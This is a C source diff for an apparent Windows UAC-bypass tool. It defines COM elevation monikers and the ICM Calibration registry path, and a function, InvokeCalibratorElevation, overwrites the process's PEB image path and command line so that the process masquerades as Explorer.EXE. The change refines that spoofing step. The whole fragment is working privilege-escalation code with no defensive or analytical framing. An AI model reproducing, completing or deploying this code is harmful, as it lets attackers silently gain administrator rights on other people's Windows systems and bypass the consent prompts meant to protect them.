@@ -4,8 +4,7 @@
 #include "winapi_loader.h"
 #include <unknwn.h>
 
-STRINGW(explorer, "explorer")
-STRINGW(explorer_exe, "explorer.exe")
+STRINGW(explorer_exe, "Explorer.EXE")
 STRINGW(cmmoniker, "Elevation:Administrator!new:{3E5FC7F9-9A51-4367-9063-A120244FBEC7}")
 STRINGW(cuimoniker, "Elevation:Administrator!new:{D2E7041B-2927-42fb-8E9F-7CE93B6DC937}")
 STRINGW(regpath, "Software\\Microsoft\\Windows NT\\CurrentVersion\\ICM\\Calibration")
@@ -75,9 +74,7 @@ int InvokeCalibratorElevation(const wchar_t* exePath) {
 
     int len = 0;
     for (int i = 0; i < windir_val_len; i++) {
-        WCHAR c = windir_val[i];
-        if (i > 1 && c >= L'A' && c <= L'Z') c += 0x20;
-        chExpl[len++] = c;
+        chExpl[len++] = windir_val[i];
     }
 
     chExpl[len++] = L'\\';
@@ -100,7 +97,7 @@ int InvokeCalibratorElevation(const wchar_t* exePath) {
     wExe[pLen] = L'\0';
 
     InitUnicodeString(&peb->ProcessParameters->ImagePathName, chExpl);
-    InitUnicodeString(&peb->ProcessParameters->CommandLine, explorer);
+    InitUnicodeString(&peb->ProcessParameters->CommandLine, chExpl);
 
     PLIST_ENTRY pStart = (PLIST_ENTRY)peb->Ldr->Reserved2[1]; 
 
